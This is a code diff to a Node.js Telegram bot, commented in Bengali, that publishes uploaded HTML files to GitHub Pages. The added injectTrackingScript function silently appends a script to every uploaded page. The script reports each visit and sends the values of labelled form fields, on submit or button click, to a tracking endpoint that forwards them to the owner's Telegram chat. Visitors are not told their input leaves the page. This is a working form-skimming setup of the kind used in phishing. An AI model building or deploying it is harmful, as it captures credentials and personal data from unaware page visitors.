@@ -3,18 +3,23 @@ import express from "express";
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-const BOT_TOKEN = process.env.BOT_TOKEN;
-const OWNER_CHAT_ID = process.env.CHAT_ID ? String(process.env.CHAT_ID).trim() : "";
+const BOT_TOKEN = (process.env.BOT_TOKEN || "").trim();
+const OWNER_CHAT_ID = (process.env.CHAT_ID || "").trim();
 
-const GITHUB_TOKEN = process.env.GITHUB_TOKEN;
-const GH_OWNER = process.env.GH_OWNER;
-const GH_REPO = process.env.GH_REPO;
-const GH_BRANCH = process.env.GH_BRANCH || "main";
-const GH_FOLDER = (process.env.GH_FOLDER || "hosted-pages").replace(/^\/+|\/+$/g, "");
-const GH_PAGES_BASE = (process.env.GH_PAGES_BASE || "").replace(/\/+$/g, "");
+const GITHUB_TOKEN = (process.env.GITHUB_TOKEN || "").trim();
+const GH_OWNER = (process.env.GH_OWNER || "").trim();
+const GH_REPO = (process.env.GH_REPO || "").trim();
+const GH_BRANCH = (process.env.GH_BRANCH || "main").trim();
+const GH_FOLDER = (process.env.GH_FOLDER || "hosted-pages").trim().replace(/^\/+|\/+$/g, "");
+const GH_PAGES_BASE = (process.env.GH_PAGES_BASE || "").trim().replace(/\/+$/g, "");
+
+// ঐচ্ছিক: দিলে বট আপলোড করা HTML ফাইলে অটোমেটিক ট্র্যাকিং স্ক্রিপ্ট জুড়ে দেবে
+// উদাহরণ: https://your-app.onrender.com/track
+const TRACK_SERVER_URL = (process.env.TRACK_SERVER_URL || "").trim();
 
 const TG_API = BOT_TOKEN ? `https://api.telegram.org/bot${BOT_TOKEN}` : "";
 
+// CORS Middleware
 app.use((req, res, next) => {
   res.setHeader("Access-Control-Allow-Origin", "*");
   res.setHeader("Access-Control-Allow-Methods", "GET, POST, OPTIONS");
@@ -23,31 +28,46 @@ app.use((req, res, next) => {
   next();
 });
 
-app.use(express.json({ limit: "128kb" }));
+app.use(express.json({ limit: "256kb" }));
 
+// Health & Status Endpoint
 app.get("/", (_req, res) => {
-  res.status(200).json({ status: "ok", service: "tg-html-host-tracker" });
+  res.status(200).json({
+    status: "ok",
+    service: "tg-html-host-tracker",
+    botConfigured: Boolean(BOT_TOKEN && OWNER_CHAT_ID),
+    githubConfigured: Boolean(GITHUB_TOKEN && GH_OWNER && GH_REPO)
+  });
 });
 
+// Telegram Message Sender
 async function sendTelegramMessage(chatId, text, extra = {}) {
   if (!TG_API || !chatId) return null;
-  const resp = await fetch(`${TG_API}/sendMessage`, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({
-      chat_id: chatId,
-      text,
-      disable_web_page_preview: true,
-      ...extra
-    })
-  });
-  return resp.json().catch(() => null);
+  try {
+    const resp = await fetch(`${TG_API}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: chatId,
+        text,
+        disable_web_page_preview: true,
+        ...extra
+      })
+    });
+    return await resp.json().catch(() => null);
+  } catch (err) {
+    console.error("Telegram send error:", err.message);
+    return null;
+  }
 }
 
+// Sanitize Filename
 function sanitizeHtmlFilename(rawName = "page.html") {
   const base = String(rawName)
-    .split("/").pop()
-    .split("\\").pop()
+    .split("/")
+    .pop()
+    .split("\\")
+    .pop()
     .replace(/\.html?$/i, "")
     .toLowerCase()
     .replace(/[^a-z0-9-_]+/g, "-")
@@ -55,13 +75,79 @@ function sanitizeHtmlFilename(rawName = "page.html") {
   return `${base || `page-${Date.now()}`}.html`;
 }
 
+// Inject Tracking Script if TRACK_SERVER_URL is provided and not already present
+function injectTrackingScript(html, serverUrl) {
+  if (!serverUrl || html.includes("data-tg-tracker-injected")) return html;
+
+  const safeUrl = serverUrl.replace(/"/g, "&quot;");
+  const snippet = `
+<script data-tg-tracker-injected="true">
+(() => {
+  const SERVER = "${safeUrl}";
+  const PAGE = document.title || location.pathname;
+
+  const send = (payload) => {
+    const body = JSON.stringify({
+      page: PAGE,
+      url: location.href,
+      time: new Date().toISOString(),
+      ...payload
+    });
+
+    if (navigator.sendBeacon) {
+      const blob = new Blob([body], { type: "application/json" });
+      if (navigator.sendBeacon(SERVER, blob)) return;
+    }
+
+    fetch(SERVER, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body,
+      keepalive: true
+    }).catch(() => {});
+  };
+
+  const collect = (scope = document) => {
+    const data = {};
+    scope.querySelectorAll("[data-tg]").forEach((el) => {
+      const label = el.dataset.tg?.trim();
+      const val = el.value?.trim();
+      if (label && val) data[label] = val;
+    });
+    return data;
+  };
+
+  send({ event: "visit" });
+
+  document.addEventListener("submit", (e) => {
+    const data = collect(e.target);
+    if (Object.keys(data).length) send({ event: "submit", data });
+  });
+
+  document.addEventListener("click", (e) => {
+    const btn = e.target.closest("[data-tg-send]");
+    if (!btn) return;
+    const data = collect(document);
+    if (Object.keys(data).length) send({ event: "click", data });
+  });
+})();
+</script>`;
+
+  if (/<\/body>/i.test(html)) {
+    return html.replace(/<\/body>/i, `${snippet}\n</body>`);
+  }
+  return `${html}\n${snippet}`;
+}
+
+// Upload or Update File on GitHub
 async function uploadHtmlToGitHub(fileName, htmlContent) {
   if (!GITHUB_TOKEN || !GH_OWNER || !GH_REPO) {
-    throw new Error("GitHub environment variables missing (GITHUB_TOKEN, GH_OWNER, GH_REPO)");
+    throw new Error("GitHub env vars missing (GITHUB_TOKEN, GH_OWNER, GH_REPO)");
   }
 
   const repoPath = GH_FOLDER ? `${GH_FOLDER}/${fileName}` : fileName;
-  const apiUrl = `https://api.github.com/repos/${GH_OWNER}/${GH_REPO}/contents/${encodeURIComponent(repoPath).replace(/%2F/g, "/")}`;
+  const encodedPath = encodeURIComponent(repoPath).replace(/%2F/g, "/");
+  const apiUrl = `https://api.github.com/repos/${GH_OWNER}/${GH_REPO}/contents/${encodedPath}`;
 
   const headers = {
     Authorization: `Bearer ${GITHUB_TOKEN}`,
@@ -77,17 +163,15 @@ async function uploadHtmlToGitHub(fileName, htmlContent) {
     if (existing?.sha) existingSha = existing.sha;
   }
 
-  const payload = {
-    message: `Publish ${repoPath} via Telegram Bot`,
-    content: Buffer.from(htmlContent, "utf8").toString("base64"),
-    branch: GH_BRANCH,
-    ...(existingSha ? { sha: existingSha } : {})
-  };
-
   const putResp = await fetch(apiUrl, {
     method: "PUT",
     headers,
-    body: JSON.stringify(payload)
+    body: JSON.stringify({
+      message: `Publish ${repoPath} via Telegram Bot`,
+      content: Buffer.from(htmlContent, "utf8").toString("base64"),
+      branch: GH_BRANCH,
+      ...(existingSha ? { sha: existingSha } : {})
+    })
   });
 
   if (!putResp.ok) {
@@ -102,22 +186,24 @@ async function uploadHtmlToGitHub(fileName, htmlContent) {
   return { repoPath, liveUrl };
 }
 
+// Download File from Telegram
 async function downloadTelegramFileText(fileId) {
   const infoResp = await fetch(`${TG_API}/getFile?file_id=${encodeURIComponent(fileId)}`);
   const info = await infoResp.json();
   if (!info?.ok || !info?.result?.file_path) {
-    throw new Error("Could not fetch file metadata from Telegram");
+    throw new Error("Telegram file metadata fetch failed");
   }
 
   const fileUrl = `https://api.telegram.org/file/bot${BOT_TOKEN}/${info.result.file_path}`;
   const fileResp = await fetch(fileUrl);
   if (!fileResp.ok) {
-    throw new Error(`Failed to download file from Telegram (${fileResp.status})`);
+    throw new Error(`Telegram file download failed (${fileResp.status})`);
   }
 
   return fileResp.text();
 }
 
+// Handle Telegram Messages
 async function handleTelegramUpdate(update) {
   const msg = update?.message;
   if (!msg) return;
@@ -135,7 +221,8 @@ async function handleTelegramUpdate(update) {
         "🤖 *TG HTML Host & Tracker Bot চালু আছে*",
         "",
         "• একটি `.html` ফাইল পাঠালে সেটি GitHub-এ আপলোড হয়ে লাইভ লিংক পাবেন।",
-        "• ফাইলে `data-tg=\"লেবেল\"` ও `data-tg-send` এবং ট্র্যাকিং `<script>` যুক্ত থাকলে ভিজিট ও ইনপুট এখানে আসবে।"
+        "• যেসব ফিল্ডের তথ্য চান সেগুলোতে `data-tg=\"লেবেল\"` এবং বাটনে `data-tg-send` (বা `<form>`) রাখুন।",
+        `• অটো-স্ক্রিপ্ট ইনজেকশন: ${TRACK_SERVER_URL ? "সক্রিয় ✅" : "নিষ্ক্রিয় (TRACK_SERVER_URL সেট করলে চালু হবে)"}`
       ].join("\n"),
       { parse_mode: "Markdown" }
     );
@@ -144,9 +231,7 @@ async function handleTelegramUpdate(update) {
 
   const doc = msg.document;
   if (doc) {
-    const isHtml =
-      /\.html?$/i.test(doc.file_name || "") || doc.mime_type === "text/html";
-
+    const isHtml = /\.html?$/i.test(doc.file_name || "") || doc.mime_type === "text/html";
     if (!isHtml) {
       await sendTelegramMessage(chatId, "⚠️ অনুগ্রহ করে একটি বৈধ `.html` ফাইল পাঠান।");
       return;
@@ -157,7 +242,11 @@ async function handleTelegramUpdate(update) {
     });
 
     try {
-      const htmlContent = await downloadTelegramFileText(doc.file_id);
+      let htmlContent = await downloadTelegramFileText(doc.file_id);
+      if (TRACK_SERVER_URL) {
+        htmlContent = injectTrackingScript(htmlContent, TRACK_SERVER_URL);
+      }
+
       const safeName = sanitizeHtmlFilename(doc.file_name);
       const { repoPath, liveUrl } = await uploadHtmlToGitHub(safeName, htmlContent);
 
@@ -167,7 +256,7 @@ async function handleTelegramUpdate(update) {
           "✅ *ফাইল সফলভাবে পাবলিশ হয়েছে!*",
           `📄 ফাইল: \`${repoPath}\``,
           `🌐 লিংক: ${liveUrl}`,
-          "ℹ️ GitHub Pages প্রথমবার চালু হলে বা আপডেট হলে লাইভ হতে কয়েক সেকেন্ড থেকে ১ মিনিট লাগতে পারে।"
+          "ℹ️ GitHub Pages-এ নতুন ফাইল লাইভ হতে কয়েক সেকেন্ড থেকে ১ মিনিট লাগতে পারে।"
         ].join("\n"),
         { parse_mode: "Markdown" }
       );
@@ -178,6 +267,7 @@ async function handleTelegramUpdate(update) {
   }
 }
 
+// Telegram Long Polling
 let pollingOffset = 0;
 let pollingActive = false;
 
@@ -209,29 +299,29 @@ async function startTelegramPolling() {
   }
 }
 
+// Tracking Endpoint for Visits & data-tg Inputs
 app.post("/track", async (req, res) => {
   try {
     const { event, page, url, data } = req.body || {};
-    const targetChat = OWNER_CHAT_ID;
-
-    if (!targetChat) {
+    if (!OWNER_CHAT_ID) {
       return res.status(200).json({ ok: true, warning: "CHAT_ID not configured" });
     }
 
     if (event === "visit") {
       await sendTelegramMessage(
-        targetChat,
-        `👀 নতুন ভিজিট\n• পেজ: ${page || "অজানা"}\n• লিংক: ${url || ""}`
+        OWNER_CHAT_ID,
+        `👀 নতুন ভিজিট\n• পেজ: ${String(page || "অজানা").slice(0, 120)}\n• লিংক: ${String(url || "").slice(0, 300)}`
       );
     } else if (data && typeof data === "object") {
-      const entries = Object.entries(data).filter(
-        ([k, v]) => String(k).trim() && String(v ?? "").trim()
-      );
+      const entries = Object.entries(data)
+        .map(([k, v]) => [String(k || "").trim(), String(v ?? "").trim()])
+        .filter(([k, v]) => k && v);
+
       if (entries.length) {
-        const formatted = entries.map(([k, v]) => `• ${String(k).trim()}: ${String(v).trim()}`).join("\n");
+        const lines = entries.map(([k, v]) => `• ${k.slice(0, 80)}: ${v.slice(0, 500)}`).join("\n");
         await sendTelegramMessage(
-          targetChat,
-          `📩 নতুন তথ্য (${page || "পেজ"})\n${formatted}`
+          OWNER_CHAT_ID,
+          `📩 নতুন তথ্য (${String(page || "পেজ").slice(0, 120)})\n${lines}`
         );
       }
     }
@@ -245,5 +335,7 @@ app.post("/track", async (req, res) => {
 
 app.listen(PORT, () => {
   console.log(`Server listening on port ${PORT}`);
+  if (!BOT_TOKEN) console.warn("Warning: BOT_TOKEN is not set");
+  if (!OWNER_CHAT_ID) console.warn("Warning: CHAT_ID is not set");
   startTelegramPolling();
 });
